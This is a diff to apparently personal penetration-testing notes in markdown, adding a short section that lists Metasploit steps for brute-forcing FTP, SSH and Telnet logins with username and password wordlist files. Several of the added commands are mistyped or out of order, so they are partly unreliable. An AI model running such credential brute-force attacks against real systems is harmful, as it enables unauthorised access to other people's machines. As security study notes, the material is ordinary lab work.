@@ -178,6 +178,25 @@ mibs +SNMPv2-MIB:SNMPv2-SMI:SNMPv2-TC
 ```bash
 snmptranslate -On SNMPv2-MIB::sysUpTime.0
 ```
+##   brute force attack
+```bash
+BRUTE FORCE ATTACk
+creat 2 files username  and password .txt formate
+for ftp 
+msfconsole 
+>search ftp_login
+>use 0
+for ssh
+>use 0
+>ssh_login
+for telnet 
+>use 1
+>set rhost ip
+>set USER_FILE/root/user.txt
+>set PASS_FILE/root/password.txt
+set STOP_NO_SUCCESS true
+run
+```
 
 ## 3.7 Verify the Windows Hostname
 
